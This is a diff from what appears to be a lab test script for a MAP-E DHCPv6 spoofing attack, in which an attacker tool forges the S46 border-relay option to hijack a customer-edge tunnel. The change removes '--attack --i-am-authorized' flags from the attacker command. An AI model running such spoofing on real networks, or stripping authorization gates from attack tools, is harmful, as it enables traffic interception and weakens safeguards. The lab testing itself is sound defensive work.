@@ -80,7 +80,7 @@ else no "BASELINE datapath incomplete (ping=${BASE_PING:-0} br=${BASE_BR:-0} net
 echo "== attack: mape-s46-spoof (Preference 255 + forged OPTION_S46_BR=${ATTACKER}) =="
 onsh ce "ip -6 tunnel del mapce0 2>/dev/null; true"
 onbg provisioner python3 /opt/lab/legit_prov.py -i eth1 --br "$REAL_BR" --preference 100 --timeout 25
-onbg attacker $PT mape s46-spoof --attack --i-am-authorized --target "$ACCESS" -i eth1 \
+onbg attacker $PT mape s46-spoof --target "$ACCESS" -i eth1 \
      --mode mape --br "$ATTACKER" -c 0 --timeout 25
 sleep 1
 CE_OUT2=$(on ce python3 /opt/lab/ce_provision.py -i eth1 --dev mapce0 --window 6 2>&1)
